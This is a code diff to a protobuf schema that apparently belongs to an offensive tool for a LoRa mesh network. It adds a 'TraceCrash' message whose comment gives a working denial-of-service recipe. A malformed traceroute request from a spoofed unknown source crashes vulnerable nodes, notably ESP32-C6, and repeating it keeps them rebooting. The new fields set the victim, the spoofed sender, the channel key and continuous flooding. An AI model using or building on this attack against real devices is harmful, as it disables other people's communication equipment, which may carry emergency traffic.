@@ -165,6 +165,21 @@ message NodeBlast {
                              // hearing nodes reply with their own NodeInfo (harvest the mesh)
 }
 
+// trkill — the traceroute crash. Fire the minimal traceroute request
+// (Data{portnum=70, want_response=true}, EMPTY RouteDiscovery, no bitfield) from
+// an unknown source at a victim; on vulnerable nodes (notably ESP32-C6) the
+// reply path wedges the CPU -> interrupt watchdog reboot. Repeat to hold it down.
+// See memory/project_traceroute_c6_dos.md.
+message TraceCrash {
+  uint32 target = 1;       // victim node id (header `to`) — must be a real node
+  uint32 from = 2;         // spoofed source (0 => fresh random unknown id per packet)
+  uint32 channel = 3;      // header channel hash byte (0 => 0x08 default)
+  bytes key = 4;           // channel PSK (empty/1/16/32; empty => default)
+  int32 count = 5;         // total packets, 0 = continuous
+  uint32 interval_ms = 6;  // gap between packets (0 => 500 ms)
+  bool stop = 7;
+}
+
 // Actual logs — first-class, typed, not loose text frames.
 enum LogLevel {
   LOG_INFO = 0;
